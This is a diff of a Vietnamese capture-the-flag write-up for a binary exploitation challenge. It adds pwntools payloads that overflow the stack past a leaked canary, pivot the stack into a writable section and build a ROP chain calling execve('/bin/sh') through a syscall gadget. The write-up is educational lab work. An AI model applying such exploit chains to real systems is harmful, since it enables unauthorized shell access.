@@ -91,9 +91,6 @@ sa(b'> ',payload)
 
 
 Đồng thời ghi đè để loop về hàm main 
-  
-Bước 4 :
-- Sau khi stack pivot xong , chương trình sẽ loop lại về hàm gift, và  ta đã có thể leak được libc :
 ```python
 payload = b'A'*24
 payload += p64(canary_leak)
@@ -103,11 +100,26 @@ payload += p64(fake_rbp)
 payload += p64(exe_main)
 sa(b'> ',payload)
 ```
+  
+Bước 4 :
+- Sau khi stack pivot xong , chương trình sẽ loop lại về hàm gift, và  ta đã có thể leak được libc :
+```python
+payload = b'A'*40
+sa(b'> ',payload)
+```
   <img width="1110" height="300" alt="image" src="https://github.com/user-attachments/assets/042b3587-c4d7-491b-a574-e30b79d637d8" />
   <img width="809" height="200" alt="image" src="https://github.com/user-attachments/assets/c9c9348c-39c9-4a7f-862d-d46042f37ddf" />
 
 -  Nhập lần 2 ghi đè rip thành gadget pop rax để gán rax bằng 1 đia chỉ rw section
-
+```python
+payload = b'A'*0x18
+payload += p64(canary_leak)
+payload += p64(fake_rbp_2)
+payload += p64(pop_rax)
+payload += p64(fake_rbp_2) 
+payload += p64(exe_main-0x71)
+sa(b'> ',payload)
+```
 -  Loop về read,tại đây rsi = rax = rw_section ---> ghi dữ liêu vào trong rw section 
 
   <img width="482" height="137" alt="image" src="https://github.com/user-attachments/assets/c6aed2a7-8ade-4093-a426-2404a51525ed" />
@@ -115,8 +127,26 @@ sa(b'> ',payload)
   <img width="782" height="218" alt="image" src="https://github.com/user-attachments/assets/703f15d0-c4c2-4b76-a2b4-27cdddd6d780" />
 
 - Nhập  các ROPgadget cần thiết vào trong rw section
+- Do sau khi leave,ret rbp thay đổi thành rw section mà rsi đang trỏ đến, thì khi xem lại ta thấy được vị trí rbp-0x28 mới đã bằng 0 nên ta có thể nhập 2 lần ,lần lượt ở rbp và vị trí rbp -0x20 (QUÁ NGON!!!)
 
-- Ta có lần lượt pop rsi(cho bằng 0), pop rdi(cho bằng địa chỉ chứa /bin/sh), pop rax(cho bằng 0x3b)
+payload tại rbp:
+```python
+payload = p64(fake_rbp_2)
+payload += p64(pop_rdi)
+payload += p64(fake_rbp_2-0x10)
+payload += p64(pop_rsi)
+payload +=p64(0)
+payload += p64(pop_rax)
+payload += p64(0x3b)
+payload += p64(syscall)
+```
+payload ghi vào rbp -0x20
+```python
+payload =b'A'*0x10
+payload += b'/bin/sh\x00'
+payload +=p64(canary_leak)
+```
+- Lần lượt pop rsi(cho bằng 0), pop rdi(cho bằng địa chỉ chứa /bin/sh), pop rax(cho bằng 0x3b)
 
   <img width="852" height="371" alt="image" src="https://github.com/user-attachments/assets/a99bca7a-bd94-4246-8d92-d83dfc38ccf8" />
 
